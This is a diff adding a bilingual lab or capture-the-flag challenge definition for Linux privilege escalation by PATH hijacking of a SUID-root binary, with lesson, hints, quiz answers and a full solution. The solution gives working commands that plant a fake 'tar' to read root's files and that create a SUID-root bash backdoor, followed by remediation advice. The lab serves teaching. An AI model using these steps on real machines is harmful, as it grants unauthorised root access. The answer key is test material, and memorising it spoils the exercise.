@@ -1,0 +1,231 @@
+id: pe03-path
+path: privesc
+area: privesc
+level: facile
+score: 4
+order: 3
+tags: [privesc, suid, path-hijacking, search-path]
+guides: [linux-base, privesc-linux, report]
+cwes: [426, 427]
+title: {it: "PE03 · Da utente a root dirottando il PATH", en: "PE03 · From user to root by hijacking PATH"}
+summary:
+  it: "Un piccolo binario SUID di root richiama un comando senza percorso assoluto. Metti il tuo eseguibile prima nel PATH e il programma lo lancia come root."
+  en: "A small root-owned SUID binary calls a command without an absolute path. Put your own executable first in PATH and the program runs it as root."
+lesson:
+  it: |
+    ## I binari SUID e la ricerca dei comandi
+    Un programma con il bit **SUID** gira sempre con i privilegi del suo **proprietario** (spesso root),
+    indipendentemente da chi lo lancia. Se quel programma esegue un comando esterno **senza percorso
+    assoluto** (per esempio `tar` invece di `/usr/bin/tar`), il sistema lo cerca nelle cartelle elencate
+    nella variabile d'ambiente **`$PATH`**, una per una, in ordine.
+
+    ## Il difetto: il PATH lo controlli tu
+    Il contenuto di `$PATH` lo decidi **tu**, utente non privilegiato. Se metti una cartella tua
+    **all'inizio** del PATH e ci piazzi un file eseguibile con lo **stesso nome** del comando cercato,
+    verra' eseguito **il tuo**. E siccome a lanciarlo e' un binario SUID root, il tuo file gira **come root**.
+
+    ## Come si procede
+    ```
+    find / -perm -4000 -type f 2>/dev/null   # trova i binari SUID
+    strings /usr/local/bin/sysreport          # quali comandi chiama? con percorso o per nome?
+    ```
+    Se un comando e' chiamato **per nome** (senza `/`), e' dirottabile:
+    ```
+    mkdir /tmp/evil
+    printf '#!/bin/sh\ncat /root/root.txt\n' > /tmp/evil/tar
+    chmod +x /tmp/evil/tar
+    PATH=/tmp/evil:$PATH /usr/local/bin/sysreport
+    ```
+    La tecnica si chiama **PATH hijacking** (CWE-426 *Untrusted Search Path*, CWE-427 *Uncontrolled Search
+    Path Element*).
+
+    La guida *Privilege escalation Linux* ha la checklist completa: i binari SUID sono tra le prime voci.
+  en: |
+    ## SUID binaries and command lookup
+    A program with the **SUID** bit always runs with its **owner's** privileges (often root), no matter who
+    launches it. If that program runs an external command **without an absolute path** (for example `tar`
+    instead of `/usr/bin/tar`), the system looks it up in the directories listed in the **`$PATH`**
+    environment variable, one by one, in order.
+
+    ## The flaw: you control PATH
+    The content of `$PATH` is decided by **you**, the unprivileged user. If you put a directory of yours
+    **first** in PATH and drop an executable with the **same name** as the command it looks for, **yours**
+    gets run. And since a SUID-root binary is launching it, your file runs **as root**.
+
+    ## How to proceed
+    ```
+    find / -perm -4000 -type f 2>/dev/null   # find SUID binaries
+    strings /usr/local/bin/sysreport          # which commands does it call? by path or by name?
+    ```
+    If a command is called **by name** (no `/`), it is hijackable:
+    ```
+    mkdir /tmp/evil
+    printf '#!/bin/sh\ncat /root/root.txt\n' > /tmp/evil/tar
+    chmod +x /tmp/evil/tar
+    PATH=/tmp/evil:$PATH /usr/local/bin/sysreport
+    ```
+    The technique is called **PATH hijacking** (CWE-426 *Untrusted Search Path*, CWE-427 *Uncontrolled
+    Search Path Element*).
+
+    The *Linux privilege escalation* guide has the full checklist: SUID binaries are among the first items.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo di monitoraggio della *Ditta Morandi*, **10.66.33.10**,
+    con le credenziali **utente / utente**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. trova un binario SUID di root scritto male, sfrutta il modo in cui cerca i comandi e **diventa root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **quale variabile d'ambiente** hai sfruttato e
+       **come si chiama** la tecnica.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s monitoring node, **10.66.33.10**, with the
+    credentials **utente / utente**.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. find a badly written root SUID binary, abuse the way it looks up commands and **become root**;
+    3. read the final flag (`/root/root.txt`) and note **which environment variable** you abused and
+       **what the technique is called**.
+networks:
+  - {name: lan, subnet: 10.66.33.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.33.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: envvar, points: 5, prompt: {it: "Quale variabile d'ambiente viene sfruttata per dirottare il comando?", en: "Which environment variable is abused to hijack the command?"}, answers: ["PATH", "path", "$PATH", "re:\\$?[Pp][Aa][Tt][Hh]"]}
+  - {id: tecnica, points: 10, prompt: {it: "Come si chiama la tecnica usata?", en: "What is the name of the technique used?"}, answers: ["PATH hijacking", "path hijacking", "dirottamento del PATH", "dirottamento PATH", "re:[Pp][Aa][Tt][Hh][ -]?[Hh]ijack", "re:dirottament.*[Pp][Aa][Tt][Hh]"]}
+  - {id: suid, points: 5, prompt: {it: "Quale caratteristica del binario fa sì che il comando dirottato giri come root?", en: "Which feature of the binary makes the hijacked command run as root?"}, answers: ["SUID", "suid", "setuid", "bit suid", "re:[Ss][Uu][Ii][Dd]", "re:[Ss][Ee][Tt][Uu][Ii][Dd]"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso cerca i programmi che girano con i privilegi del proprietario: `find / -perm -4000 -type f 2>/dev/null`. Spicca `/usr/local/bin/sysreport` (SUID root).", en: "After login look for programs that run with their owner's privileges: `find / -perm -4000 -type f 2>/dev/null`. `/usr/local/bin/sysreport` stands out (SUID root)."}}
+  - {cost: 5, text: {it: "Guarda cosa fa quel binario senza eseguirlo: `strings /usr/local/bin/sysreport`. Chiama `tar` **per nome**, non con il percorso assoluto: lo cerchera' nel tuo `$PATH`.", en: "See what that binary does without running it: `strings /usr/local/bin/sysreport`. It calls `tar` **by name**, not by absolute path: it will look it up in your `$PATH`."}}
+  - {cost: 8, text: {it: "Crea un finto `tar` prima nel PATH: `mkdir /tmp/evil; printf '#!/bin/sh\\ncat /root/root.txt\\n' > /tmp/evil/tar; chmod +x /tmp/evil/tar`. Poi `PATH=/tmp/evil:$PATH /usr/local/bin/sysreport`: il tuo `tar` gira come root.", en: "Create a fake `tar` earlier in PATH: `mkdir /tmp/evil; printf '#!/bin/sh\\ncat /root/root.txt\\n' > /tmp/evil/tar; chmod +x /tmp/evil/tar`. Then `PATH=/tmp/evil:$PATH /usr/local/bin/sysreport`: your `tar` runs as root."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.33.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # accenna a uno strumento 'sysreport'
+    id                              # utente normale: nessun gruppo speciale, niente sudo
+    ```
+
+    ## 2. Trova il binario SUID
+    I binari SUID girano con i privilegi del proprietario. Cercali:
+    ```
+    find / -perm -4000 -type f 2>/dev/null
+    # ... /usr/local/bin/sysreport
+    ls -l /usr/local/bin/sysreport
+    # -rwsr-xr-x 1 root root ...   -> bit SUID (la 's'), proprietario root
+    ```
+
+    ## 3. Capisci cosa fa (senza i sorgenti)
+    ```
+    strings /usr/local/bin/sysreport
+    # ... tar -czf /tmp/sysreport.tgz /etc/hostname /etc/os-release 2>/dev/null ...
+    ```
+    `tar` e' richiamato **per nome**, non come `/usr/bin/tar`: verra' cercato nel tuo `$PATH`.
+
+    ## 4. Dirotta il PATH e prendi root
+    Crea un eseguibile chiamato `tar` in una cartella tua e mettila **all'inizio** del PATH:
+    ```
+    mkdir -p /tmp/evil
+    cat > /tmp/evil/tar <<'EOF'
+    #!/bin/sh
+    cat /root/root.txt
+    EOF
+    chmod +x /tmp/evil/tar
+    PATH=/tmp/evil:$PATH /usr/local/bin/sysreport
+    # sysreport (SUID root) esegue il TUO tar come root -> stampa /root/root.txt
+    ```
+    In alternativa, per una shell di root stabile, fatti copiare una bash con il bit SUID:
+    ```
+    cat > /tmp/evil/tar <<'EOF'
+    #!/bin/sh
+    cp /bin/bash /tmp/rootbash
+    chmod 4755 /tmp/rootbash
+    EOF
+    chmod +x /tmp/evil/tar
+    PATH=/tmp/evil:$PATH /usr/local/bin/sysreport
+    ls -l /tmp/rootbash             # -rwsr-xr-x root  -> bash SUID root
+    /tmp/rootbash -p                # euid=0
+    id
+    cat /root/root.txt
+    ```
+    (`-p` evita che bash abbassi i privilegi.)
+
+    ## Perche' succede e come si corregge
+    - **Percorso di ricerca non attendibile** (CWE-426/427): un programma privilegiato non deve mai chiamare
+      comandi per nome. Rimedio: usare **sempre il percorso assoluto** (`/usr/bin/tar`).
+    - **PATH ereditato dall'utente**: il programma si fida di una variabile che l'utente controlla. Rimedio:
+      all'avvio impostare un PATH sicuro e fisso (`setenv("PATH","/usr/bin:/bin",1)`) prima di qualunque
+      `system`/`exec*`, oppure evitare la shell usando `execve` con percorso assoluto.
+    - **Bit SUID su un programma che lancia una shell** (`system`): e' una scorciatoia verso root. Rimedio:
+      togliere il SUID se non indispensabile (`chmod u-s /usr/local/bin/sysreport`) e far girare la
+      diagnostica da un servizio dedicato con privilegi minimi.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.33.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # mentions a 'sysreport' tool
+    id                              # a normal user: no special groups, no sudo
+    ```
+
+    ## 2. Find the SUID binary
+    SUID binaries run with their owner's privileges. Look for them:
+    ```
+    find / -perm -4000 -type f 2>/dev/null
+    # ... /usr/local/bin/sysreport
+    ls -l /usr/local/bin/sysreport
+    # -rwsr-xr-x 1 root root ...   -> SUID bit (the 's'), owner root
+    ```
+
+    ## 3. Understand what it does (without the source)
+    ```
+    strings /usr/local/bin/sysreport
+    # ... tar -czf /tmp/sysreport.tgz /etc/hostname /etc/os-release 2>/dev/null ...
+    ```
+    `tar` is called **by name**, not as `/usr/bin/tar`: it will be looked up in your `$PATH`.
+
+    ## 4. Hijack PATH and take root
+    Create an executable called `tar` in a directory of yours and put it **first** in PATH:
+    ```
+    mkdir -p /tmp/evil
+    cat > /tmp/evil/tar <<'EOF'
+    #!/bin/sh
+    cat /root/root.txt
+    EOF
+    chmod +x /tmp/evil/tar
+    PATH=/tmp/evil:$PATH /usr/local/bin/sysreport
+    # sysreport (SUID root) runs YOUR tar as root -> prints /root/root.txt
+    ```
+    Alternatively, for a stable root shell, have it copy a SUID bash:
+    ```
+    cat > /tmp/evil/tar <<'EOF'
+    #!/bin/sh
+    cp /bin/bash /tmp/rootbash
+    chmod 4755 /tmp/rootbash
+    EOF
+    chmod +x /tmp/evil/tar
+    PATH=/tmp/evil:$PATH /usr/local/bin/sysreport
+    ls -l /tmp/rootbash             # -rwsr-xr-x root  -> SUID root bash
+    /tmp/rootbash -p                # euid=0
+    id
+    cat /root/root.txt
+    ```
+    (`-p` keeps bash from dropping privileges.)
+
+    ## Why it happens and how to fix it
+    - **Untrusted search path** (CWE-426/427): a privileged program must never call commands by name. Fix:
+      always use the **absolute path** (`/usr/bin/tar`).
+    - **User-controlled PATH**: the program trusts a variable the user controls. Fix: at startup set a safe,
+      fixed PATH (`setenv("PATH","/usr/bin:/bin",1)`) before any `system`/`exec*`, or avoid the shell and
+      use `execve` with an absolute path.
+    - **SUID bit on a program that spawns a shell** (`system`): it is a shortcut to root. Fix: drop SUID if
+      not strictly needed (`chmod u-s /usr/local/bin/sysreport`) and run the diagnostics from a dedicated
+      least-privilege service.
